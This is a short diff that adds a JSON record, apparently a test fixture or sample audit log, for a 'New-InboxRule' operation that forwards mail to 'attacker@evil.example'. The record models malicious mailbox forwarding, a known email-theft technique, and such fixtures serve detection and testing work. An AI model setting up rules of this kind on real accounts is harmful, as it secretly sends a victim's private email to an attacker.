@@ -1,0 +1,4 @@
+{
+  "Operation": "New-InboxRule",
+  "ForwardTo": "attacker@evil.example"
+}
